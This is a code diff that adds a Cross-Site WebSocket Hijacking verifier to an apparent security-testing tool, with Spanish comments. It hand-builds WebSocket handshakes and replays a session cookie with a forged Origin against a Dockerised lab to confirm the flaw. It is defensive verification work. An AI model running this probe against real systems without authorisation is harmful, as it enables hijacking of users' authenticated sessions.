@@ -16385,3 +16385,267 @@ def verify_generic_cryptographic_weakness(
         step("desmontando el laboratorio generico...")
         if lab is not None:
             lab.teardown()
+
+
+# ---------------------------------------------------------------------------
+# verify_generic_websocket_hijacking
+# ---------------------------------------------------------------------------
+
+_WS_GUID = "258EAFA5-E914-47DA-95CA-C5AB0DC85B11"
+
+
+def _ws_build_handshake(host: str, port: int, path: str, origin: str,
+                        extra_headers: Optional[dict] = None) -> tuple:
+    """Construye un handshake WebSocket crudo (RFC 6455) y devuelve (request_bytes,
+    sec_websocket_key) -- la clave se necesita despues para validar el Sec-WebSocket-Accept
+    de la respuesta y asi distinguir un upgrade WS genuino de un 101 cualquiera."""
+    import base64
+    import secrets as _secrets_mod
+
+    key = base64.b64encode(_secrets_mod.token_bytes(16)).decode()
+    lines = [
+        f"GET {path} HTTP/1.1",
+        f"Host: {host}:{port}",
+        "Upgrade: websocket",
+        "Connection: Upgrade",
+        f"Sec-WebSocket-Key: {key}",
+        "Sec-WebSocket-Version: 13",
+        f"Origin: {origin}",
+    ]
+    for k, v in (extra_headers or {}).items():
+        lines.append(f"{k}: {v}")
+    req = "\r\n".join(lines) + "\r\n\r\n"
+    return req.encode(), key
+
+
+def _ws_expected_accept(key: str) -> str:
+    import base64
+    import hashlib
+    return base64.b64encode(hashlib.sha1((key + _WS_GUID).encode()).digest()).decode()
+
+
+def _ws_recv_headers(sock, timeout: float = 10.0) -> bytes:
+    sock.settimeout(timeout)
+    buf = b""
+    while b"\r\n\r\n" not in buf and len(buf) < 16384:
+        chunk = sock.recv(4096)
+        if not chunk:
+            break
+        buf += chunk
+    return buf
+
+
+def _ws_mask_frame(payload: bytes, opcode: int = 0x1) -> bytes:
+    """Frame de CLIENTE (debe ir enmascarado por spec) -- texto por defecto (opcode 0x1)."""
+    import secrets as _secrets_mod
+
+    mask = _secrets_mod.token_bytes(4)
+    plen = len(payload)
+    if plen < 126:
+        header = bytes([0x80 | opcode, 0x80 | plen])
+    elif plen < 65536:
+        header = bytes([0x80 | opcode, 0x80 | 126]) + plen.to_bytes(2, "big")
+    else:
+        header = bytes([0x80 | opcode, 0x80 | 127]) + plen.to_bytes(8, "big")
+    masked = bytes(b ^ mask[i % 4] for i, b in enumerate(payload))
+    return header + mask + masked
+
+
+def _ws_recv_frame(sock, timeout: float = 8.0) -> str:
+    """Lee UN frame del SERVIDOR (nunca enmascarado por spec) y devuelve su payload como
+    texto. Best-effort: suficiente para confirmar que llega data real, no un parser WS
+    completo (sin fragmentacion multi-frame)."""
+    sock.settimeout(timeout)
+    hdr = sock.recv(2)
+    if len(hdr) < 2:
+        return ""
+    plen = hdr[1] & 0x7F
+    if plen == 126:
+        ext = sock.recv(2)
+        plen = int.from_bytes(ext, "big")
+    elif plen == 127:
+        ext = sock.recv(8)
+        plen = int.from_bytes(ext, "big")
+    data = b""
+    while len(data) < plen:
+        chunk = sock.recv(min(4096, plen - len(data)))
+        if not chunk:
+            break
+        data += chunk
+    try:
+        return data.decode("utf-8", errors="replace")
+    except Exception:
+        return ""
+
+
+def _ws_handshake_and_probe(host: str, port: int, path: str, origin: str,
+                            cookie: str, send_message: str,
+                            timeout: float = 10.0) -> dict:
+    """Intenta UN handshake WS completo con el Origin/cookie dados. Devuelve dict con:
+    upgraded (bool, 101 + Sec-WebSocket-Accept correcto), status_line, raw_response_headers,
+    frame_payload (si send_message se proporciono y el servidor respondio algo)."""
+    import socket as _sock
+
+    out = {"upgraded": False, "status_line": "", "raw_response_headers": "",
+          "frame_payload": "", "error": ""}
+    extra_headers = {"Cookie": cookie} if cookie else {}
+    req, key = _ws_build_handshake(host, port, path, origin, extra_headers)
+    s = None
+    try:
+        s = _sock.socket(_sock.AF_INET, _sock.SOCK_STREAM)
+        s.settimeout(timeout)
+        s.connect((host, port))
+        s.sendall(req)
+        raw = _ws_recv_headers(s, timeout)
+        text = raw.decode("utf-8", errors="replace")
+        out["raw_response_headers"] = text[:2000]
+        out["status_line"] = text.split("\r\n", 1)[0] if text else ""
+        if "101" not in out["status_line"]:
+            return out
+        _accept_m = re.search(r"Sec-WebSocket-Accept:\s*([A-Za-z0-9+/=]+)", text, re.IGNORECASE)
+        if not _accept_m or _accept_m.group(1).strip() != _ws_expected_accept(key):
+            # 101 pero sin el Accept correcto -- no es un upgrade WS real (p.ej. un proxy que
+            # devuelve 101 ciego), nunca contar esto como handshake valido.
+            return out
+        out["upgraded"] = True
+        if send_message:
+            s.sendall(_ws_mask_frame(send_message.encode()))
+            out["frame_payload"] = _ws_recv_frame(s, timeout=min(timeout, 8.0))
+        return out
+    except Exception as e:
+        out["error"] = str(e)
+        return out
+    finally:
+        if s is not None:
+            try:
+                s.close()
+            except Exception:
+                pass
+
+
+def verify_generic_websocket_hijacking(
+    source_dir: str,
+    ws_path: str = "/ws",
+    on_step: Optional[Callable[[str], None]] = None,
+    budget_s: float = 900.0,
+    dockerfile_body: str = "", extra_files: Optional[dict] = None,
+    setup_commands: Optional[List[str]] = None,
+    auth_cookie: str = "",
+    send_message: str = "",
+    confirm_string: str = "",
+) -> WpVerifyResult:
+    """Verifica Cross-Site WebSocket Hijacking (CSWSH) generico, agnostico de stack.
+
+    La primitiva: el handshake WS es una peticion HTTP normal (GET + Upgrade), asi que el
+    navegador de la victima adjunta sus cookies de sesion AUNQUE la pagina que abre la
+    conexion sea de otro origen -- si el servidor no valida la cabecera Origin durante el
+    handshake, cualquier pagina de terceros puede abrir el mismo WebSocket autenticado y leer/
+    enviar lo que la victima podria.
+
+    Metodologia (prueba dura, nunca solo el codigo 101):
+    1. Handshake de CONTROL con Origin legitimo (mismo host:puerto del lab) + la cookie dada.
+       Si ni esto consigue un upgrade real (101 + Sec-WebSocket-Accept correcto), el endpoint
+       no es WS o no es alcanzable -- se aborta sin veredicto (nunca verified=True sin baseline).
+    2. Handshake de ATAQUE con un Origin forjado claramente de otro sitio (simulando la pagina
+       del atacante) reutilizando la MISMA cookie -- el navegador la enviaria igual, el
+       atacante no necesita robarla.
+    3. Solo si el handshake de ATAQUE TAMBIEN sube a 101 con Sec-WebSocket-Accept correcto, Y
+       (cuando se dio `send_message`/`confirm_string`) el servidor devuelve la misma evidencia
+       que en el control, se marca verified=True: el Origin no se esta comprobando y la sesion
+       de la victima es secuestrable desde cualquier sitio.
+    """
+    step = on_step or (lambda _m: None)
+    res = WpVerifyResult()
+    if not _docker_daemon_ok():
+        res.available = False
+        res.detail = "sin daemon Docker alcanzable"
+        res.limitations.append("verificacion dinamica NO intentada: sin daemon Docker")
+        return res
+
+    boot = _bootstrap_generic_lab(source_dir, step, res, budget_s,
+                                  dockerfile_body=dockerfile_body, extra_files=extra_files,
+                                  setup_commands=setup_commands)
+    if boot is None:
+        return res
+    lab, base_url, container = boot
+    try:
+        from urllib.parse import urlparse as _up
+        _parsed = _up(base_url)
+        host = _parsed.hostname or "127.0.0.1"
+        port = _parsed.port or (443 if _parsed.scheme == "https" else 80)
+        legit_origin = f"{_parsed.scheme}://{host}:{port}"
+        attacker_origin = "http://binoracle-attacker-cswsh.test"
+
+        step(f"websocket-hijacking: handshake de CONTROL (Origin legitimo={legit_origin}) "
+             f"contra {ws_path}...")
+        control = _ws_handshake_and_probe(host, port, ws_path, legit_origin,
+                                          auth_cookie, send_message)
+        res.evidence["control_status_line"] = control["status_line"]
+        if not control["upgraded"]:
+            res.ok = True
+            res.detail = (f"websocket-hijacking: el handshake de CONTROL con Origin legitimo "
+                          f"no completo un upgrade WS real en {ws_path} "
+                          f"(status={control['status_line'] or control['error']}) -- no se "
+                          f"puede establecer baseline, sin veredicto")
+            res.limitations.append("el endpoint no respondio con un upgrade WebSocket valido; "
+                                   "revisa ws_path/auth_cookie")
+            step(f"websocket-hijacking: sin baseline — {res.detail}")
+            return res
+
+        if confirm_string and confirm_string not in control["frame_payload"]:
+            res.ok = True
+            res.detail = (f"websocket-hijacking: el handshake de CONTROL subio a WS pero el "
+                          f"confirm_string '{confirm_string[:40]}' no aparecio en la respuesta "
+                          f"del servidor -- la sonda no esta tocando el dato esperado, sin "
+                          f"veredicto")
+            step(f"websocket-hijacking: baseline sin confirm_string — {res.detail}")
+            return res
+
+        step(f"websocket-hijacking: handshake de ATAQUE (Origin forjado={attacker_origin}) "
+             f"reutilizando la misma cookie...")
+        attack = _ws_handshake_and_probe(host, port, ws_path, attacker_origin,
+                                         auth_cookie, send_message)
+        res.evidence["attack_status_line"] = attack["status_line"]
+        res.evidence["attacker_origin"] = attacker_origin
+
+        _attack_confirmed = attack["upgraded"] and (
+            not confirm_string or confirm_string in attack["frame_payload"])
+
+        if _attack_confirmed:
+            res.verified = True
+            res.ok = True
+            res.confidence = "confirmed"
+            res.evidence["control_frame_payload"] = control["frame_payload"][:400]
+            res.evidence["attack_frame_payload"] = attack["frame_payload"][:400]
+            res.detail = (f"CSWSH CONFIRMADO: el handshake WS en {ws_path} se completo "
+                          f"(101 + Sec-WebSocket-Accept valido) con un Origin forjado "
+                          f"('{attacker_origin}') identico al resultado con Origin legitimo -- "
+                          f"el servidor no valida Origin durante el handshake, cualquier pagina "
+                          f"de terceros puede secuestrar la sesion WS de la victima")
+            step("websocket-hijacking: VERIFICADO — Origin no validado, handshake cruzado "
+                "exitoso con la misma evidencia que el control")
+            _add_exploit_evidence(
+                res=res, method="GET", url=base_url.rstrip("/") + ws_path,
+                resp_or_body=attack["raw_response_headers"],
+                highlight=attack["status_line"],
+                caption_es=f"CSWSH CONFIRMADO: handshake WS aceptado con Origin forjado "
+                           f"'{attacker_origin}' (idéntico resultado que con Origin legítimo).",
+                caption_en=f"CSWSH CONFIRMED: WS handshake accepted with forged Origin "
+                           f"'{attacker_origin}' (identical result to the legitimate Origin).",
+            )
+        else:
+            res.ok = True
+            res.confidence = "confirmed"
+            res.detail = (f"websocket-hijacking: el handshake con Origin forjado "
+                          f"('{attacker_origin}') NO reprodujo el resultado del control "
+                          f"(status={attack['status_line'] or attack['error']}) -- el servidor "
+                          f"parece validar Origin correctamente, no explotable")
+            step(f"websocket-hijacking: no verificado — {res.detail}")
+        return res
+    except Exception as e:
+        res.detail = f"error inesperado en verify_generic_websocket_hijacking: {e}"
+        return res
+    finally:
+        step("desmontando el laboratorio (websocket-hijacking)...")
+        if lab is not None:
+            lab.teardown()
